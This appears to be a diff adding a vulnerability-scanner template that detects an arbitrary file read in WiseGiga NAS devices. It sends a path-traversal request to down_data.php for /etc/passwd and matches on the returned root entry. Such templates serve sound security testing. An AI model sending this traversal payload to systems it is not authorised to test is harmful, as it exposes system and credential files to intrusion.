@@ -1,0 +1,28 @@
+id: wisegiga-nas-lfi
+info:
+  name: WiseGiga NAS - Arbitrary File Read
+  severity: high
+  tags:
+  - wisegiga
+  - lfi
+  - nas
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/down_data.php?filename=../../../../../../../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - file/unknown
+  - type: status
+    status:
+    - 200
